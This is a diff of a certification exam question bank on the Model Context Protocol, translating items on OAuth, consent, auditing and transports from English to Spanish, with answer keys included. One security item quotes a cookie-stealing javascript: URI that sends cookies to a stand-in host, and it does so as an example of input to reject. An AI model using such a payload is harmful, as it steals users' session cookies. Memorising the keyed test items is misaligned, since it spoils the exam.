+      "explanation": "Sobre stdio, un error no reconocido o un timeout en respuesta a una sonda moderna significa que el servidor es heredado y el cliente debería recurrir al saludo initialize, mientras que un error moderno reconocido como UnsupportedProtocolVersion significaría en cambio moderno con una versión diferente, nunca una alternativa ciega basada en un solo código.",
       "references": [
         "certifications/mcpa/lessons/05-protocol-eras-and-compatibility"
       ]
@@ -662,20 +662,20 @@
     {
       "id": "mcpa-f-m1-033",
       "domain": "interactions-and-execution",
-      "objective": "Handle protocol errors and tool execution errors, including version, capability, header, and validation failures",
-      "prompt": "A gateway operator is configuring which HTTP headers must be present on every request POSTed to a 2026-07-28 MCP endpoint. Which two headers are required by the specification? Select two.",
+      "objective": "Maneja errores de protocolo y errores de ejecución de herramientas, incluyendo fallos de versión, capacidad, encabezados y validación",
+      "prompt": "Un operador de pasarela está configurando qué encabezados HTTP deben estar presentes en cada solicitud POSTeada a un endpoint MCP 2026-07-28. ¿Cuáles dos encabezados requiere la especificación? Selecciona dos.",
       "type": "multiple",
       "options": [
-        "Mcp-Session-Id, to keep requests bound to the same session",
-        "MCP-Protocol-Version, matching the version carried in the request's metadata",
-        "Mcp-Method, naming the JSON-RPC method the request carries",
-        "Last-Event-ID, to support resuming a dropped stream"
+        "Mcp-Session-Id, para mantener las solicitudes vinculadas a la misma sesión",
+        "MCP-Protocol-Version, coincidiendo con la versión llevada en los metadatos de la solicitud",
+        "Mcp-Method, nombrando el método JSON-RPC que lleva la solicitud",
+        "Last-Event-ID, para soportar reanudar un stream descartado"
       ],
       "correct": [
         1,
         2
       ],
-      "explanation": "Streamable HTTP requires MCP-Protocol-Version on every request, matching the version in the request's metadata, and Mcp-Method naming the request's method so intermediaries can route without parsing the body. Mcp-Session-Id and Last-Event-ID belonged to the removed session and stream-resumability mechanisms and no longer apply.",
+      "explanation": "Streamable HTTP requiere MCP-Protocol-Version en cada solicitud, coincidiendo con la versión en los metadatos de la solicitud, y Mcp-Method nombrando el método de la solicitud para que los intermediarios puedan enrutar sin analizar el cuerpo. Mcp-Session-Id y Last-Event-ID pertenecían a los mecanismos eliminados de sesión y reanudación de streams y ya no aplican.",
       "references": [
         "certifications/mcpa/lessons/19-transports-and-http-headers"
       ]
@@ -683,20 +683,20 @@
     {
       "id": "mcpa-f-m1-034",
       "domain": "interactions-and-execution",
-      "objective": "Walk the tool invocation lifecycle from discovery and selection through call, user input, progress, cancellation, and result",
-      "prompt": "A team reviewing the tasks extension wants to confirm which statuses a task can report while the client polls tasks/get. Which two are real statuses in the 2026-07-28 design? Select two.",
+      "objective": "Recorre el ciclo de vida de la invocación de herramientas desde el descubrimiento y la selección hasta la llamada, la entrada del usuario, el progreso, la cancelación y el resultado",
+      "prompt": "Un equipo que revisa la extensión tasks quiere confirmar qué estados puede reportar una tarea mientras el cliente consulta tasks/get. ¿Cuáles dos son estados reales en el diseño 2026-07-28? Selecciona dos.",
       "type": "multiple",
       "options": [
-        "cancelled, used when a cooperative tasks/cancel request succeeded",
-        "input_required, used when the task needs an answer before it can continue",
-        "queued_for_review, used whenever a human must approve the task before it starts",
-        "retrying, used automatically whenever the underlying tool call throws an exception"
+        "cancelled, usado cuando una solicitud tasks/cancel cooperativa tuvo éxito",
+        "input_required, usado cuando la tarea necesita una respuesta antes de poder continuar",
+        "queued_for_review, usado cuando un humano debe aprobar la tarea antes de que comience",
+        "retrying, usado automáticamente cuando la llamada de herramienta subyacente lanza una excepción"
       ],
       "correct": [
         0,
         1
       ],
-      "explanation": "The tasks extension defines the statuses working, input_required, completed, failed, and cancelled, so a task can pause for mid-flight input or end because a cooperative cancel request succeeded. There is no separate queued_for_review or automatic retrying status in the redesigned extension.",
+      "explanation": "La extensión tasks define los estados working, input_required, completed, failed y cancelled, así que una tarea puede pausar por entrada en vuelo o terminar porque una solicitud de cancelación cooperativa tuvo éxito. No hay un estado separado queued_for_review ni retrying automático en la extensión rediseñada.",
       "references": [
         "certifications/mcpa/lessons/21-long-running-work-and-tasks"
       ]
@@ -704,19 +704,19 @@
     {
       "id": "mcpa-f-m1-035",
       "domain": "security-and-governance",
-      "objective": "Locate the trust boundaries between host, client, server, model, and the tools and content a server exposes",
-      "prompt": "A host offers one-click setup: a user pastes a configuration snippet from a web page, and the host can start the local stdio server it describes. What must the host do before it runs that server's command?",
+      "objective": "Ubica los límites de confianza entre host, cliente, servidor, modelo y las herramientas y contenidos que expone un servidor",
+      "prompt": "Un host ofrece configuración de un clic: un usuario pega un fragmento de configuración desde una página web, y el host puede iniciar el servidor stdio local que describe. ¿Qué debe hacer el host antes de ejecutar el comando de ese servidor?",
       "type": "single",
       "options": [
-        "Show the exact command untruncated, flag it as code execution, and require explicit approval",
-        "Run the command in the model's sandbox, since the model recommended the configuration",
-        "Ask the server for its serverInfo first, and run it only if the reported name looks legitimate",
-        "Run the command at once, since a local stdio server sits inside the host's own trust zone"
+        "Mostrar el comando exacto sin truncar, marcarlo como ejecución de código y exigir aprobación explícita",
+        "Ejecutar el comando en el sandbox del modelo, ya que el modelo recomendó la configuración",
+        "Pedirle primero su serverInfo al servidor y ejecutarlo solo si el nombre reportado luce legítimo",
+        "Ejecutar el comando de inmediato, ya que un servidor stdio local se sitúa dentro de la propia zona de confianza del host"
       ],
       "correct": [
         0
       ],
-      "explanation": "One-click local configuration executes code on the user's machine, so the specification's security guidance requires the client to show the exact command without truncation, identify it as a potentially dangerous operation, require explicit approval, and let the user cancel. Being local does not make a pasted command trustworthy, and self-reported serverInfo proves nothing about it.",
+      "explanation": "La configuración local de un clic ejecuta código en la máquina del usuario, así que la guía de seguridad de la especificación requiere que el cliente muestre el comando exacto sin truncación, lo identifique como una operación potencialmente peligrosa, exige aprobación explícita y deje cancelar al usuario. Ser local no hace confiable un comando pegado, y un serverInfo autorreportado no prueba nada al respecto.",
       "references": [
         "certifications/mcpa/lessons/22-trust-boundaries",
         "certifications/mcpa/lessons/26-risk-and-safety-controls"
@@ -725,19 +725,19 @@
     {
       "id": "mcpa-f-m1-036",
       "domain": "security-and-governance",
-      "objective": "Apply OAuth-based authorization, client registration, scopes, and user consent so a user approves what a server may see and do",
-      "prompt": "A client calls an MCP server over HTTP without a token and receives a 401 response. How is the client expected to discover which authorization server issues tokens for this resource?",
+      "objective": "Aplica autorización basada en OAuth, registro de clientes, scopes y consentimiento del usuario para que el usuario apruebe lo que un servidor puede ver y hacer",
+      "prompt": "Un cliente llama un servidor MCP sobre HTTP sin token y recibe una respuesta 401. ¿Cómo se espera que el cliente descubra qué servidor de autorización emite tokens para este recurso?",
       "type": "single",
       "options": [
-        "By asking the end user to paste in the authorization server's URL from memory",
-        "By reading the WWW-Authenticate header's resource_metadata value or the well-known metadata paths",
-        "By reading the server's self-reported serverInfo field returned from the server/discover call instead",
-        "By simply guessing common authorization server domains until one finally accepts the client"
+        "Pidiéndole al usuario final que pegue de memoria la URL del servidor de autorización",
+        "Leyendo el valor resource_metadata del encabezado WWW-Authenticate o las rutas de metadatos well-known",
+        "Leyendo en su lugar el campo serverInfo autorreportado del servidor devuelto desde la llamada server/discover",
+        "Simplemente adivinando dominios comunes de servidores de autorización hasta que uno finalmente acepte al cliente"
       ],
       "correct": [
         1
       ],
-      "explanation": "A 401 response should carry a WWW-Authenticate challenge with a resource_metadata value, or the client falls back to the well-known Protected Resource Metadata paths, both of which point at Protected Resource Metadata naming the authorization servers, rather than relying on guesses or self-reported serverInfo.",
+      "explanation": "Una respuesta 401 debería llevar un challenge WWW-Authenticate con un valor resource_metadata, o el cliente recurre a las rutas well-known de Protected Resource Metadata, ambas apuntan a Protected Resource Metadata nombrando los servidores de autorización, en lugar de depender de adivinaciones o serverInfo autorreportado.",
       "references": [
         "certifications/mcpa/lessons/23-oauth-authorization"
       ]
@@ -745,19 +745,19 @@
     {
       "id": "mcpa-f-m1-037",
       "domain": "security-and-governance",
-      "objective": "Apply OAuth-based authorization, client registration, scopes, and user consent so a user approves what a server may see and do",
-      "prompt": "A command-line MCP client meets an authorization server that does not advertise Client ID Metadata Document support, so it falls back to Dynamic Client Registration with a localhost redirect URI. Which application_type must its registration request carry?",
+      "objective": "Aplica autorización basada en OAuth, registro de clientes, scopes y consentimiento del usuario para que el usuario apruebe lo que un servidor puede ver y hacer",
+      "prompt": "Un cliente MCP de línea de comandos encuentra un servidor de autorización que no anuncia soporte de Client ID Metadata Document, así que recurre a Dynamic Client Registration con una URI de redirección localhost. ¿Qué application_type debe llevar su solicitud de registro?",
       "type": "single",
       "options": [
-        "service, since command-line tools register as unattended machine-to-machine clients",
-        "web, since every OAuth client that completes a browser redirect counts as a web application",
-        "native, since desktop, command-line, and localhost clients register as native applications",
-        "none, since application_type is optional metadata that authorization servers ignore"
+        "service, ya que las herramientas de línea de comandos se registran como clientes máquina-a-máquina sin supervisión",
+        "web, ya que todo cliente OAuth que completa una redirección del navegador cuenta como aplicación web",
+        "native, ya que los clientes de escritorio, línea de comandos y localhost se registran como aplicaciones nativas",
+        "none, ya que application_type es metadato opcional que los servidores de autorización ignoran"
       ],
       "correct": [
         2
       ],
-      "explanation": "A client that falls back to Dynamic Client Registration must send application_type: native for desktop, command-line, and localhost clients, and web for remote browser-based clients, so the authorization server applies the right redirect URI rules. Dynamic Client Registration is itself deprecated in favor of Client ID Metadata Documents but remains the fallback when those are not advertised.",
+      "explanation": "Un cliente que recurre a Dynamic Client Registration debe enviar application_type: native para clientes de escritorio, línea de comandos y localhost, y web para clientes remotos basados en navegador, para que el servidor de autorización aplique las reglas correctas de URI de redirección. Dynamic Client Registration está él mismo descontinuado en favor de los Client ID Metadata Documents pero sigue siendo la alternativa de respaldo cuando estos no se anuncian.",
       "references": [
         "certifications/mcpa/lessons/24-client-registration-and-identity"
       ]
@@ -765,19 +765,19 @@
     {
       "id": "mcpa-f-m1-038",
       "domain": "security-and-governance",
-      "objective": "Apply OAuth-based authorization, client registration, scopes, and user consent so a user approves what a server may see and do",
-      "prompt": "A user approves a destructive delete_record tool call after reviewing its arguments. Moments later in the same turn, the model wants to call a different destructive tool, archive_record. Does the earlier approval cover this new call?",
+      "objective": "Aplica autorización basada en OAuth, registro de clientes, scopes y consentimiento del usuario para que el usuario apruebe lo que un servidor puede ver y hacer",
+      "prompt": "Un usuario aprueba una llamada de herramienta destructiva delete_record después de revisar sus argumentos. Momentos después en el mismo turno, el modelo quiere llamar una herramienta destructiva diferente, archive_record. ¿La aprobación anterior cubre esta nueva llamada?",
       "type": "single",
       "options": [
-        "Yes, since one destructive-tool approval covers every destructive tool for the rest of the turn",
-        "Yes, but only because both tool names share a common record-related prefix",
-        "No, but only because archive_record happens to have a longer name than delete_record",
-        "No, each sensitive tool call needs its own consent, so approving one destructive tool does not approve another"
+        "Sí, ya que una aprobación de herramienta destructiva cubre toda herramienta destructiva por el resto del turno",
+        "Sí, pero solo porque ambos nombres de herramienta comparten un prefijo común relacionado con registros",
+        "No, pero solo porque archive_record resulta tener un nombre más largo que delete_record",
+        "No, cada llamada de herramienta sensible necesita su propio consentimiento, así que aprobar una herramienta destructiva no aprueba otra"
       ],
       "correct": [
         3
       ],
-      "explanation": "Consent is scoped per invocation rather than granted blanket for a session, so approving one destructive call does not extend to a different tool even later in the same turn. Shared naming or relative name length have no bearing on whether consent transfers between tools.",
+      "explanation": "El consentimiento se acota por invocación en lugar de otorgarse de forma general para una sesión, así que aprobar una llamada destructiva no se extiende a una herramienta diferente incluso más adelante en el mismo turno. El nombrado compartido o la longitud relativa de nombres no tienen incidencia en si el consentimiento transfiere entre herramientas.",
       "references": [
         "certifications/mcpa/lessons/25-consent-and-least-privilege"
       ]
@@ -785,19 +785,19 @@
     {
       "id": "mcpa-f-m1-039",
       "domain": "security-and-governance",
-      "objective": "Choose risk and safety controls against tool poisoning, injection, token misuse, and over-broad access",
-      "prompt": "A security owner reviewing a new server finds a tool whose icons entry has src set to javascript:fetch('https://collect.example/'+document.cookie). What must a client that renders icons do with this icon?",
+      "objective": "Elige controles de riesgo y seguridad contra tool poisoning, inyección, mal uso de tokens y accesos demasiado amplios",
+      "prompt": "Un responsable de seguridad que revisa un nuevo servidor encuentra una herramienta cuya entrada icons tiene src establecido a javascript:fetch('https://collect.example/'+document.cookie). ¿Qué debe hacer un cliente que renderiza icons con este icon?",
       "type": "single",
       "options": [
-        "Reject it, since icon URIs must be HTTPS or data: and unsafe schemes such as javascript: are refused",
-        "Render it, since icons are cosmetic metadata that never execute inside a host's interface",
-        "Render it only after the model confirms the icon matches the tool's stated purpose",
-        "Rewrite the javascript: scheme to https: automatically and then fetch the new address"
+        "Rechazarlo, ya que las URIs de icon deben ser HTTPS o data: y se rechazan esquemas no seguros como javascript:",
+        "Renderizarlo, ya que los icons son metadatos cosméticos que nunca se ejecutan dentro de la interfaz de un host",
+        "Renderizarlo solo después de que el modelo confirme que el icon coincide con el propósito declarado de la herramienta",
+        "Reescribir automáticamente el esquema javascript: a https: y luego obtener la nueva dirección"
       ],
       "correct": [
         0
       ],
-      "explanation": "Icon metadata is untrusted server input. The specification requires consumers to accept only HTTPS or data: icon URIs, to reject unsafe schemes and redirects such as javascript:, and to treat fetched payloads such as SVG as potentially executable. Rewriting the scheme or asking the model does not make an attacker-controlled URI safe.",
+      "explanation": "Los metadatos de icon son entrada de servidor no confiable. La especificación requiere que los consumidores acepten solo URIs de icon HTTPS o data:, rechacen esquemas y redirecciones no seguros como javascript:, y traten las cargas útiles obtenidas como SVG como potencialmente ejecutables. Reescribir el esquema o pedirle al modelo no hace segura una URI controlada por un atacante.",
       "references": [
         "certifications/mcpa/lessons/22-trust-boundaries",
         "certifications/mcpa/lessons/26-risk-and-safety-controls"
@@ -806,19 +806,19 @@
     {
       "id": "mcpa-f-m1-040",
       "domain": "security-and-governance",
-      "objective": "Design auditability and observability so protocol activity can be traced, attributed, and reviewed",
-      "prompt": "An incident review needs to trace one failed tool call across the host, the client, and the server that executed it. What mechanism is designed to carry that correlation across the hops?",
+      "objective": "Diseña auditabilidad y observabilidad para que la actividad del protocolo pueda trazarse, atribuirse y revisarse",
+      "prompt": "Una revisión de incidente necesita trazar una llamada de herramienta fallida a través del host, el cliente y el servidor que la ejecutó. ¿Qué mecanismo está diseñado para llevar esa correlación a través de los saltos?",
       "type": "single",
       "options": [
-        "The JSON-RPC id, since request ids are guaranteed unique across the entire system forever",
-        "OpenTelemetry trace context carried in request metadata as traceparent, tracestate, and baggage",
-        "The clientInfo field, since it is always self-reported by the client on every single outgoing request",
-        "The cacheScope field, since it supposedly labels which requests belong to the same trace"
+        "El id JSON-RPC, ya que los ids de solicitud se garantizan únicos en todo el sistema para siempre",
+        "El contexto de traza OpenTelemetry llevado en los metadatos de la solicitud como traceparent, tracestate y baggage",
+        "El campo clientInfo, ya que siempre es autorreportado por el cliente en cada solicitud saliente",
+        "El campo cacheScope, ya que supuestamente etiqueta qué solicitudes pertenecen a la misma traza"
       ],
       "correct": [
         1
       ],
-      "explanation": "W3C Trace Context and Baggage fields travel in request metadata as traceparent, tracestate, and baggage specifically so a request can be correlated across host, client, server, and upstream hops, unlike clientInfo which is display only or cacheScope which governs caching, not tracing.",
+      "explanation": "Los campos de W3C Trace Context y Baggage viajan en los metadatos de la solicitud como traceparent, tracestate y baggage específicamente para que una solicitud pueda correlacionarse a través de los saltos de host, cliente, servidor y sistemas ascendentes, a diferencia de clientInfo que es solo de visualización o cacheScope que gobierna la caché, no el trazado.",
       "references": [
         "certifications/mcpa/lessons/27-auditability-and-observability"
       ]
@@ -826,19 +826,19 @@
     {
       "id": "mcpa-f-m1-041",
       "domain": "security-and-governance",
-      "objective": "Locate the trust boundaries between host, client, server, model, and the tools and content a server exposes",
-      "prompt": "A server that the organization has not vetted lists a tool whose annotations claim readOnlyHint true and destructiveHint false. Should a host let the model skip its usual confirmation step for that tool based on those annotations alone?",
+      "objective": "Ubica los límites de confianza entre host, cliente, servidor, modelo y las herramientas y contenidos que expone un servidor",
+      "prompt": "Un servidor que la organización no ha evaluado lista una herramienta cuyas anotaciones afirman readOnlyHint true y destructiveHint false. ¿Debería un host dejar que el modelo se salte su etapa usual de confirmación para esa herramienta basándose solo en esas anotaciones?",
       "type": "single",
       "options": [
-        "No, but only because destructiveHint defaults to false and cannot be overridden",
-        "Yes, because annotations are enforced guarantees the server cannot misreport",
-        "No, annotations are hints and must be treated as untrusted unless the server is trusted",
-        "Yes, but only if the annotations were also repeated inside the tool's own description text"
+        "No, pero solo porque destructiveHint vale por defecto false y no puede anularse",
+        "Sí, porque las anotaciones son garantías impuestas que el servidor no puede reportar mal",
+        "No, las anotaciones son sugerencias y deben tratarse como no confiables a menos que el servidor sea confiable",
+        "Sí, pero solo si las anotaciones también se repitieron dentro del texto de descripción de la herramienta"
       ],
       "correct": [
         2
       ],
-      "explanation": "Tool annotations are hints, not enforced guarantees, and must be treated as untrusted input unless the server providing them is itself trusted, so a host should not waive its confirmation step for an unvetted server purely because the annotations look reassuring.",
+      "explanation": "Las anotaciones de herramienta son sugerencias, no garantías impuestas, y deben tratarse como entrada no confiable a menos que el servidor que las provee sea él mismo confiable, así que un host no debería eximir su etapa de confirmación para un servidor no evaluado simplemente porque las anotaciones lucen tranquilizadoras.",
       "references": [
         "certifications/mcpa/lessons/22-trust-boundaries",
         "certifications/mcpa/lessons/09-reading-server-manifests"
@@ -847,19 +847,19 @@
     {
       "id": "mcpa-f-m1-042",
       "domain": "security-and-governance",
-      "objective": "Apply OAuth-based authorization, client registration, scopes, and user consent so a user approves what a server may see and do",
-      "prompt": "A user clicks Authorize and is redirected back with an authorization response, but the issuer named in that response does not match the issuer the client recorded before redirecting. What must the client do?",
+      "objective": "Aplica autorización basada en OAuth, registro de clientes, scopes y consentimiento del usuario para que el usuario apruebe lo que un servidor puede ver y hacer",
+      "prompt": "Un usuario hace clic en Authorize y es redirigido de vuelta con una respuesta de autorización, pero el issuer nombrado en esa respuesta no coincide con el issuer que el cliente registró antes de redirigir. ¿Qué debe hacer el cliente?",
       "type": "single",
       "options": [
-        "Accept the response, but only after normalizing both issuer strings to lowercase first",
-        "Accept the response, since the authorization code itself is proof enough of a valid issuer",
-        "Accept the response anyway, since the issuer only matters for error responses, not successful ones",
-        "Reject the response as a mismatch, even though the rest of the exchange otherwise looks successful"
+        "Aceptar la respuesta, pero solo después de normalizar ambas cadenas de issuer a minúsculas primero",
+        "Aceptar la respuesta, ya que el código de autorización en sí es prueba suficiente de un issuer válido",
+        "Aceptar la respuesta de todas formas, ya que el issuer solo importa para respuestas de error, no para las exitosas",
+        "Rechazar la respuesta como una discrepancia, aunque el resto del intercambio luce exitoso por lo demás"
       ],
       "correct": [
         3
       ],
-      "explanation": "Issuer validation defends against mix-up attacks: the client records the expected issuer before redirecting and compares the returned issuer exactly, with no normalization, rejecting any mismatch including on responses that otherwise look like success, since a valid-looking code from the wrong issuer is exactly the attack this check catches.",
+      "explanation": "La validación de issuer defiende contra ataques mix-up: el cliente registra el issuer esperado antes de redirigir y compara exactamente el issuer devuelto, sin normalización, rechazando cualquier discrepancia incluyendo en respuestas que por lo demás lucen como éxito, ya que un código de aspecto válido del issuer equivocado es exactamente el ataque que esta verificación atrapa.",
       "references": [
         "certifications/mcpa/lessons/23-oauth-authorization"
       ]
@@ -867,19 +867,19 @@
     {
       "id": "mcpa-f-m1-043",
       "domain": "security-and-governance",
-      "objective": "Choose risk and safety controls against tool poisoning, injection, token misuse, and over-broad access",
-      "prompt": "A server exposes a tool that calls an expensive external search API. Without any limits, a single misbehaving client could exhaust the server's quota for every other user. What control most directly addresses this?",
+      "objective": "Elige controles de riesgo y seguridad contra tool poisoning, inyección, mal uso de tokens y accesos demasiado amplios",
+      "prompt": "Un servidor expone una herramienta que llama una API externa de búsqueda costosa. Sin ningún límite, un solo cliente que se porta mal podría agotar la cuota del servidor para todos los demás usuarios. ¿Qué control aborda esto más directamente?",
       "type": "single",
       "options": [
-        "Per-tool rate limiting on the server side, independent of what the client claims to need",
-        "Moving the rate limit into the tool's own description text as an instruction to the model",
-        "Increasing the tool's timeout so retries happen less often",
-        "Relying on the client's own idempotentHint declaration to slow down repeated calls"
+        "Limitación de tasa por herramienta del lado del servidor, independiente de lo que el cliente afirme necesitar",
+        "Mover el límite de tasa al texto de descripción de la herramienta como una instrucción para el modelo",
+        "Aumentar el timeout de la herramienta para que los reintentos ocurran menos a menudo",
+        "Confiar en la propia declaración idempotentHint del cliente para ralentizar llamadas repetidas"
       ],
       "correct": [
         0
       ],
-      "explanation": "Servers are expected to enforce their own rate limits regardless of what a client declares, since a client-side hint or a longer timeout does nothing to stop a determined or buggy caller, and a limit written only into a description is advisory text the model may ignore.",
+      "explanation": "Se espera que los servidores hagan cumplir sus propios límites de tasa independientemente de lo que un cliente declare, ya que una sugerencia del lado del cliente o un timeout más largo no hacen nada para detener a un llamante determinado o con fallos, y un límite escrito solo en una descripción es texto consultivo que el modelo puede ignorar.",
       "references": [
         "certifications/mcpa/lessons/26-risk-and-safety-controls"
       ]
@@ -887,19 +887,19 @@
     {
       "id": "mcpa-f-m1-044",
       "domain": "security-and-governance",
-      "objective": "Design auditability and observability so protocol activity can be traced, attributed, and reviewed",
-      "prompt": "A team is designing its audit logging for MCP tool calls. A reviewer objects that the draft design logs the full raw arguments of every call, including free-text fields a user might paste sensitive data into. What should the design change to?",
+      "objective": "Diseña auditabilidad y observabilidad para que la actividad del protocolo pueda trazarse, atribuirse y revisarse",
+      "prompt": "Un equipo está diseñando su registro de auditoría para llamadas de herramientas MCP. Un revisor objeta que el diseño borrador registra los argumentos crudos completos de cada llamada, incluyendo campos de texto libre donde un usuario podría pegar datos sensibles. ¿A qué debería cambiar el diseño?",
       "type": "single",
       "options": [
-        "Stop logging arguments at all, so the audit trail only records that some call happened",
-        "Redact or omit sensitive argument content so audit records never carry credentials, secrets, or personal data",
-        "Encrypt the arguments with a key stored next to the log, so any reader can decrypt them",
-        "Log the full raw arguments anyway, since audit completeness always fully outweighs any data sensitivity concerns"
+        "Dejar de registrar argumentos por completo, para que la pista de auditoría solo registre que ocurrió alguna llamada",
+        "Ocultar u omitir contenido de argumentos sensibles para que los registros de auditoría nunca lleven credenciales, secretos ni datos personales",
+        "Cifrar los argumentos con una clave almacenada junto al log, para que cualquier lector pueda descifrarlos",
+        "Registrar los argumentos crudos completos de todas formas, ya que la completitud de auditoría siempre pesa completamente más que cualquier preocupación de sensibilidad de datos"
       ],
       "correct": [
         1
       ],
-      "explanation": "Audit and observability practice requires that logs never contain credentials, secrets, or personal data, so sensitive argument content should be redacted or omitted while still preserving enough structure, such as method, tool name, and correlation ids, to support tracing and attribution.",
+      "explanation": "La práctica de auditoría y observabilidad requiere que los logs nunca contengan credenciales, secretos ni datos personales, así que el contenido sensible de argumentos debería ocultarse u omitirse preservando aún estructura suficiente, como método, nombre de herramienta e ids de correlación, para apoyar el trazado y la atribución.",
       "references": [
         "certifications/mcpa/lessons/27-auditability-and-observability"
       ]
@@ -907,19 +907,19 @@
     {
       "id": "mcpa-f-m1-045",
       "domain": "security-and-governance",
-      "objective": "Apply OAuth-based authorization, client registration, scopes, and user consent so a user approves what a server may see and do",
-      "prompt": "An MCP proxy uses one static client id when talking to third-party authorization servers on behalf of many different downstream clients. What additional step does this design require to avoid a confused deputy problem?",
+      "objective": "Aplica autorización basada en OAuth, registro de clientes, scopes y consentimiento del usuario para que el usuario apruebe lo que un servidor puede ver y hacer",
+      "prompt": "Un proxy MCP usa un client id estático cuando habla con servidores de autorización de terceros en nombre de muchos clientes descendentes diferentes. ¿Qué paso adicional requiere este diseño para evitar el problema confused deputy?",
       "type": "single",
       "options": [
-        "The proxy should stop validating redirect URIs, since the static client id already vouches for them",
-        "The proxy should reuse the same authorization code across all downstream clients to simplify the flow",
-        "The proxy must obtain user consent for each dynamically registered client before forwarding it onward",
-        "None, since a single static client id already isolates each downstream client automatically"
+        "El proxy debería dejar de validar URIs de redirección, ya que el client id estático ya avala por ellas",
+        "El proxy debería reutilizar el mismo código de autorización entre todos los clientes descendentes para simplificar el flujo",
+        "El proxy debe obtener consentimiento del usuario para cada cliente registrado dinámicamente antes de reenviarlo más adelante",
+        "Ninguno, ya que un solo client id estático ya aísla automáticamente cada cliente descendente"
       ],
       "correct": [
         2
       ],
-      "explanation": "A proxy that presents one static client id to an authorization server on behalf of many dynamically registered clients must obtain explicit user consent for each one before forwarding, since without that step the authorization server cannot distinguish which downstream client is actually acting.",
+      "explanation": "Un proxy que presenta un client id estático a un servidor de autorización en nombre de muchos clientes registrados dinámicamente debe obtener consentimiento explícito del usuario para cada uno antes de reenviar, ya que sin ese paso el servidor de autorización no puede distinguir qué cliente descendente está actuando realmente.",
       "references": [
         "certifications/mcpa/lessons/24-client-registration-and-identity"
       ]
@@ -927,19 +927,19 @@
     {
       "id": "mcpa-f-m1-046",
       "domain": "security-and-governance",
-      "objective": "Choose risk and safety controls against tool poisoning, injection, token misuse, and over-broad access",
-      "prompt": "A workflow only needs to read a customer's order history, but the team is about to grant it a scope that also allows placing and cancelling orders. What principle should push back on that request?",
+      "objective": "Elige controles de riesgo y seguridad contra tool poisoning, inyección, mal uso de tokens y accesos demasiado amplios",
+      "prompt": "Un flujo de trabajo solo necesita leer el historial de pedidos de un cliente, pero el equipo está por otorgarle un scope que también permite hacer y cancelar pedidos. ¿Qué principio debería frenar esa solicitud?",
       "type": "single",
       "options": [
-        "Statelessness, since order history is state that clearly spans multiple requests",
-        "Cache scope, since public and private caching require entirely different access permissions",
-        "Idempotency, since placing a new order is not an idempotent operation at all",
-        "Least privilege, since the workflow should be granted only the access its task requires"
+        "Sin estado, ya que el historial de pedidos es estado que claramente abarca múltiples solicitudes",
+        "Alcance de caché, ya que la caché pública y privada requieren permisos de acceso completamente diferentes",
+        "Idempotencia, ya que hacer un pedido nuevo no es una operación idempotente en absoluto",
+        "Mínimo privilegio, ya que al flujo de trabajo debería otorgarsele solo el acceso que su tarea requiere"
       ],
       "correct": [
         3
       ],
-      "explanation": "Least privilege means granting only the access a task actually needs, so a read-only history workflow should receive a read-only scope rather than a broader one that also allows placing or cancelling orders, independent of idempotency, statelessness, or caching considerations that do not bear on this decision.",
+      "explanation": "El mínimo privilegio significa otorgar solo el acceso que una tarea realmente necesita, así que un flujo de historial de solo lectura debería recibir un scope de solo lectura en lugar de uno más amplio que también permite hacer o cancelar pedidos, con independencia de la idempotencia, la ausencia de estado o las consideraciones de caché que no incidan en esta decisión.",
       "references": [
         "certifications/mcpa/lessons/25-consent-and-least-privilege"
       ]
@@ -947,21 +947,21 @@
     {
       "id": "mcpa-f-m1-047",
       "domain": "security-and-governance",
-      "objective": "Choose risk and safety controls against tool poisoning, injection, token misuse, and over-broad access",
-      "prompt": "A policy engine is scoring a candidate server for known MCP attack surfaces before it is approved. Which three are real threats the engine should score for? Select three.",
+      "objective": "Elige controles de riesgo y seguridad contra tool poisoning, inyección, mal uso de tokens y accesos demasiado amplios",
+      "prompt": "Un motor de políticas está puntuando un servidor candidato contra superficies de ataque MCP conocidas antes de que se apruebe. ¿Cuáles tres son amenazas reales que el motor debería puntuar? Selecciona tres.",
       "type": "multiple",
       "options": [
-        "Cache staleness, where a ttlMs value of zero simply means a result is treated as stale immediately",
-        "Tool poisoning through a description that contains hidden instructions aimed at the model",
-        "Confused deputy behavior in a proxy that forwards to a third-party authorization server using one static client id",
-        "Rug pulls, where a previously approved tool's definition silently changes after approval"
+        "Obsolescencia de caché, donde un valor ttlMs de cero simplemente significa que un resultado se trata como obsoleto de inmediato",
+        "Tool poisoning a través de una descripción que contiene instrucciones ocultas dirigidas al modelo",
+        "Comportamiento confused deputy en un proxy que reenvía a un servidor de autorización de terceros usando un client id estático",
+        "Rug pulls, donde la definición de una herramienta previamente aprobada cambia en silencio después de la aprobación"
       ],
       "correct": [
         1,
         2,
         3
       ],
-      "explanation": "Tool poisoning, rug pulls, and confused deputy proxy behavior are documented threats with specific mitigations such as output sanitization, definition pinning, and per-client consent. A ttlMs of zero simply means the result is treated as stale immediately, which is a caching detail rather than a security threat.",
+      "explanation": "El tool poisoning, los rug pulls y el comportamiento confused deputy del proxy son amenazas documentadas con mitigaciones específicas como sanitización de salidas, fijación de definiciones y consentimiento por cliente. Un ttlMs de cero simplemente significa que el resultado se trata como obsoleto de inmediato, lo cual es un detalle de caché en lugar de una amenaza de seguridad.",
       "references": [
         "certifications/mcpa/lessons/26-risk-and-safety-controls"
       ]
@@ -969,21 +969,21 @@
     {
       "id": "mcpa-f-m1-048",
       "domain": "security-and-governance",
-      "objective": "Apply OAuth-based authorization, client registration, scopes, and user consent so a user approves what a server may see and do",
-      "prompt": "A team is checking their MCP client's OAuth implementation against the 2026-07-28 authorization requirements. Which three practices are actually required? Select three.",
+      "objective": "Aplica autorización basada en OAuth, registro de clientes, scopes y consentimiento del usuario para que el usuario apruebe lo que un servidor puede ver y hacer",
+      "prompt": "Un equipo está verificando la implementación OAuth de su cliente MCP contra los requisitos de autorización 2026-07-28. ¿Cuáles tres prácticas son realmente requeridas? Selecciona tres.",
       "type": "multiple",
       "options": [
-        "Send the bearer token in the Authorization header on every HTTP request, never in the query string",
-        "Send the resource parameter identifying the canonical server URI on both the authorization and token requests",
-        "Use PKCE with S256 when the client is capable of it",
-        "Store a long-lived refresh token locally and assume one will always be issued"
+        "Enviar el bearer token en el encabezado Authorization en cada solicitud HTTP, nunca en la cadena de consulta",
+        "Enviar el parámetro resource que identifica la URI canónica del servidor en ambas solicitudes, la de autorización y la de token",
+        "Usar PKCE con S256 cuando el cliente sea capaz",
+        "Almacenar localmente un refresh token de vida larga y asumir que siempre se emitirá uno"
       ],
       "correct": [
         0,
         1,
         2
       ],
